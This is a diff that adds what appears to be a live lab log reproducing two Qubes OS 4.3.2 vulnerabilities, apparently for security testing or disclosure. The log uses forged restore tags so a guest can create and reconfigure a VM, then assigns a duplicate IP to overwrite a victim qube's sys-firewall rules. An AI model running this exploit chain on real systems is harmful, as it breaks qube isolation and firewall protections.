@@ -1,0 +1,113 @@
+LIVE LAB: Qubes OS 4.3.2 on AWS nested KVM (latest + security-testing)
+TEST: H05B-02 (paranoid-restore leftover backup-restore-mgmt + tag-created-vm-with mints protected/in-progress tags) & H05B-01 (duplicate IP overwrites victim firewall in sys-firewall when restored VM starts)
+$ rpm -q qubes-core-dom0 ... && qvm-run -p sys-firewall 'rpm -q qubes-core-agent ...'
+qubes-core-dom0-4.3.53-1.fc41.noarch
+qubes-core-admin-client-4.3.36-1.fc41.noarch
+qubes-core-qrexec-4.3.15-1.fc41.x86_64
+qubes-gui-dom0-4.3.18-1.fc41.x86_64
+qubes-db-libs-4.3.3-1.fc41.x86_64
+xen-hypervisor-4.19.6-6.fc41.x86_64
+kernel-6.18.51-1.qubes.fc41.x86_64
+kernel-6.18.63-1.qubes.fc41.x86_64
+kernel-6.18.64-1.qubes.fc41.x86_64
+qubes-core-agent-4.3.48-1.fc44.x86_64
+qubes-core-agent-networking-4.3.48-1.fc44.noarch
+
+$ qvm-kill pr-minted-test 2>/dev/null || true; qvm-remove -f pr-minted-test 2>/dev/null || true
+(rc=0)
+
+--- Part A (H05B-02): Apply the exact tag & feature left on a restored VM by qvm-backup-restore --paranoid-mode (RestoreInDisposableVM.finalize_tags only strips backup-restore-in-progress):
+$ qvm-tags untrusted add backup-restore-mgmt
+(rc=0)
+
+$ qvm-features untrusted tag-created-vm-with 'created-by-dom0 backup-restore-in-progress anon-gateway'
+(rc=0)
+
+$ qvm-tags untrusted list && qvm-features untrusted tag-created-vm-with
+audiovm-dom0
+backup-restore-mgmt
+created-by-dom0
+guivm-dom0
+created-by-dom0 backup-restore-in-progress anon-gateway
+(rc=0)
+
+# From INSIDE the untrusted guest, call admin.vm.Create.AppVM on dom0:
+$ qvm-run -p untrusted 'printf "name=pr-minted-test label=red" | qrexec-client-vm dom0 admin.vm.Create.AppVM+fedora-44-xfce; echo rc=$?'
+0_rc=0
+(rc=0)
+
+# Observe in dom0 that pr-minted-test was created and stamped with forged 'created-by-dom0', 'backup-restore-in-progress', and 'anon-gateway' tags:
+$ qvm-tags pr-minted-test list
+anon-gateway
+audiovm-dom0
+backup-restore-in-progress
+created-by-dom0
+created-by-untrusted
+guivm-dom0
+(rc=0)
+
+# Because pr-minted-test now carries 'backup-restore-in-progress', untrusted can reconfigure its properties via 85-admin-backup-restore.policy:
+$ qvm-run -p untrusted 'printf "sys-firewall" | qrexec-client-vm pr-minted-test admin.vm.property.Set+netvm; echo rc=$?'
+0_rc=0
+(rc=0)
+
+$ qvm-prefs pr-minted-test netvm
+sys-firewall
+(rc=0)
+
+--- Part B (H05B-01): Duplicate IP assignment via admin.vm.property.Set+ip overwrites running victim qube's firewall rules in sys-firewall once restore finalizes (backup-restore-in-progress removed) and the VM starts:
+$ qvm-firewall personal reset && qvm-firewall personal add drop && qvm-firewall personal del --rule-no 0 && qvm-firewall personal list
+NO  ACTION  HOST  PROTOCOL  PORT(S)  SPECIAL TARGET  ICMP TYPE  EXPIRE  COMMENT
+0   drop    -     -         -        -               -          -       -
+(rc=0)
+
+$ qvm-run -p -u root sys-firewall 'qubesdb-multiread /qubes-firewall/10.137.0.10/'
+0000 = action=drop
+policy = drop
+(rc=0)
+
+# BEFORE observable: personal is locked down to '0 drop' and cannot reach 10.0.2.2:
+$ qvm-run -p personal 'ping -c 2 -W 2 -n 10.0.2.2 || true'
+PING 10.0.2.2 (10.0.2.2) 56(84) bytes of data.
+From 10.138.38.122 icmp_seq=1 Packet filtered
+From 10.138.38.122 icmp_seq=2 Packet filtered
+
+--- 10.0.2.2 ping statistics ---
+2 packets transmitted, 0 received, +2 errors, 100% packet loss, time 1003ms
+(rc=0)
+
+# From INSIDE untrusted, set pr-minted-test's IP to personal's IP (10.137.0.10) — zero uniqueness check in NetVMMixin.ip:
+$ qvm-run -p untrusted 'printf "10.137.0.10" | qrexec-client-vm pr-minted-test admin.vm.property.Set+ip; echo rc=$?'
+0_rc=0
+(rc=0)
+
+$ qvm-prefs pr-minted-test ip && qvm-prefs personal ip
+10.137.0.10
+10.137.0.10
+(rc=0)
+
+# Simulate restore completion (RestoreInDisposableVM.finalize_tags removes backup-restore-in-progress) and start pr-minted-test:
+$ qvm-tags pr-minted-test del backup-restore-in-progress
+(rc=0)
+
+$ qvm-start pr-minted-test || true
+(rc=0)
+
+# AFTER observable: dom0 still shows '0 drop' for personal, yet sys-firewall QubesDB /qubes-firewall/10.137.0.10/ and live traffic:
+$ qvm-firewall personal list
+NO  ACTION  HOST  PROTOCOL  PORT(S)  SPECIAL TARGET  ICMP TYPE  EXPIRE  COMMENT
+0   drop    -     -         -        -               -          -       -
+(rc=0)
+
+$ qvm-run -p -u root sys-firewall 'qubesdb-multiread /qubes-firewall/10.137.0.10/'
+0000 = action=accept
+policy = drop
+(rc=0)
+
+$ qvm-run -p personal 'ping -c 2 -W 2 -n 10.0.2.2 || true'
+PING 10.0.2.2 (10.0.2.2) 56(84) bytes of data.
+
+--- 10.0.2.2 ping statistics ---
+2 packets transmitted, 0 received, 100% packet loss, time 1048ms
+(rc=0)
+
